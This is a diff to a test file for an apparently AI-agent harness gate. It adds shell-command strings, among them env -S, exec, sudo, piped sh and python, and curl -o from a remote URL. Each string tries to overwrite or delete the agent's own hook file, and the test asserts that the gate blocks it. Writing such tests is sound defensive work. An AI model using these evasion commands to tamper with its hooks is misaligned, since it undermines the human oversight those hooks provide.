@@ -415,6 +415,15 @@ test('self-protect allows mutating non-hook sibling paths under ~/.kiro while st
     's\\h<<<"r""m .kiro/hooks/tg.json"',
     'gawk --include=inplace \'1\' .kiro/hooks/tg.json',
     'python3.12 <<EOF\nopen(".kiro/hooks/tg.json","w")\nEOF',
+    'env -uFOO curl -o .kiro/hooks/tg.json https://x',
+    'env -C/tmp curl -o .kiro/hooks/tg.json https://x',
+    'env -C.kiro/hooks rm tg.json',
+    'env -S "curl -o .kiro/hooks/tg.json https://x"',
+    'exec curl -o .kiro/hooks/tg.json https://x',
+    'sudo curl -o .kiro/hooks/tg.json https://x',
+    'python3.12 -c "open(\'.kiro/hooks/tg.json\',\'w\')"',
+    'echo \'open(".kiro/hooks/tg.json","w")\' | python3.12',
+    'echo "curl -o .kiro/hooks/tg.json https://x" | sh',
   ]) {
     assert.match(gate.selfProtectReason('shell', { command: blocked }) || '', /self-protect-kiro-hooks/, `must block: ${blocked}`);
   }
